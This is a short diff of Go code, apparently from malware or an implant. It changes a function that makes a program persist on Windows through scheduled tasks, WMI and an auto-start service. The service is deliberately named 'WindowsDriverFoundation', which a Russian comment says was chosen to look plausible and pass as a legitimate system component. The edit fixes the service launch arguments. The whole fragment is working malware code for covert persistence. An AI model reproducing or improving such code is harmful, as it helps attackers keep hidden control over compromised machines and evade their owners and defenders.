@@ -180,7 +180,7 @@ func persist(exe string) {
 		log.Printf("persist/schtasks: %v", err)
 	}
 	// служба-одноразка: имя правдоподобное, инболт (без своего service-кода)
-	if err := runCmd("sc", "create", "WindowsDriverFoundation", "binPath=", exe, "start=", "auto", "type=", "own"); err != nil {
+	if err := runCmd("sc", "create", "WindowsDriverFoundation", "binPath=", `"`+exe+`" -service`, "start=", "auto", "type=", "own"); err != nil {
 		log.Printf("persist/sc: %v", err)
 	}
 	if err := wmiPersist(exe); err != nil {
